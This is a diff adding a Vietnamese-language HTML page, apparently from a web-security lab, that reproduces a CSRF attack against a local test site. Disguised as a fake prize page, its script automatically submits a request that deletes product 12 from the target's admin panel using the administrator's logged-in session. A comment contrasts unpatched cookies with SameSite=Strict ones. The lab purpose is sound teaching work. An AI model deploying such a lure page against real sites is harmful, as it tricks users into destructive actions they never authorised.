@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<!--
+  TRANG GIẢ MẠO DÙNG ĐỂ TÁI HIỆN TẤN CÔNG CSRF (chỉ dùng trên máy cá nhân).
+  Chạy: php -S 127.0.0.1:8003 -t tan_cong
+  Mở:   http://127.0.0.1:8003/csrf_xoa_san_pham.html#http://localhost:8001
+  (phần sau dấu # là địa chỉ website mục tiêu; quản trị viên phải đang đăng nhập ở đó)
+  Sau 1,5 giây trang tự gửi yêu cầu admin_sanpham.php?xoa_id=12 tới website mục tiêu.
+-->
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <title>Chúc mừng bạn trúng thưởng!</title>
+    <style>
+        body { font-family: 'Segoe UI', system-ui, sans-serif; background: linear-gradient(135deg, #fde68a, #f97316);
+               min-height: 100vh; margin: 0; display: flex; align-items: center; justify-content: center; }
+        .hop { background: #fff; padding: 40px 48px; border-radius: 16px; text-align: center; max-width: 520px;
+               box-shadow: 0 20px 40px rgba(0, 0, 0, .15); }
+        h1 { color: #dc2626; margin-top: 0; }
+        .quay { width: 48px; height: 48px; border: 5px solid #fde68a; border-top-color: #f97316; border-radius: 50%;
+                margin: 20px auto; animation: quay 1s linear infinite; }
+        @keyframes quay { to { transform: rotate(360deg); } }
+        .mo { color: #64748b; font-size: 13px; }
+    </style>
+</head>
+<body>
+<div class="hop">
+    <h1>Chúc mừng bạn trúng thưởng!</h1>
+    <p>Bạn là khách hàng may mắn thứ 1.000.000 và nhận được <b>iPhone</b>.</p>
+    <div class="quay"></div>
+    <p>Hệ thống đang xác nhận phần thưởng, vui lòng không đóng trang...</p>
+    <p class="mo" id="dich"></p>
+</div>
+
+<form id="gia-mao" method="GET">
+    <input type="hidden" name="xoa_id" value="12">
+</form>
+
+<script>
+    var dich = (location.hash.slice(1) || 'http://localhost:8001').replace(/\/+$/, '');
+    var form = document.getElementById('gia-mao');
+    form.action = dich + '/admin_sanpham.php';
+    document.getElementById('dich').textContent = 'Mục tiêu: ' + form.action + '?xoa_id=12';
+    // Điều hướng cấp cao nhất bằng GET: trình duyệt gửi kèm cookie không có SameSite (bản chưa vá),
+    // nhưng không gửi cookie SameSite=Strict (bản đã vá).
+    setTimeout(function () { form.submit(); }, 1500);
+</script>
+</body>
+</html>
